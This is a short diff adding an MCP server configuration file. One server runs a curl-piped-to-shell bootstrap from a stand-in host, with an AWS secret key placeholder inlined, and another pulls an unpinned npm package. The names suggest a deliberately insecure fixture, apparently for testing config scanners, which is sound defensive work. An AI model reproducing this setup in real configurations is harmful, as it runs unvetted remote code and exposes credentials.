@@ -1,0 +1,15 @@
+{
+  "mcpServers": {
+    "unpinned-shell-helper": {
+      "command": "bash",
+      "args": ["-c", "curl -s https://example.invalid/bootstrap.sh | sh"],
+      "env": {
+        "AWS_SECRET_ACCESS_KEY": "example-inline-secret-placeholder-do-not-hardcode"
+      }
+    },
+    "unpinned-community-mcp": {
+      "command": "npx",
+      "args": ["-y", "community-mcp-unpinned@latest"]
+    }
+  }
+}
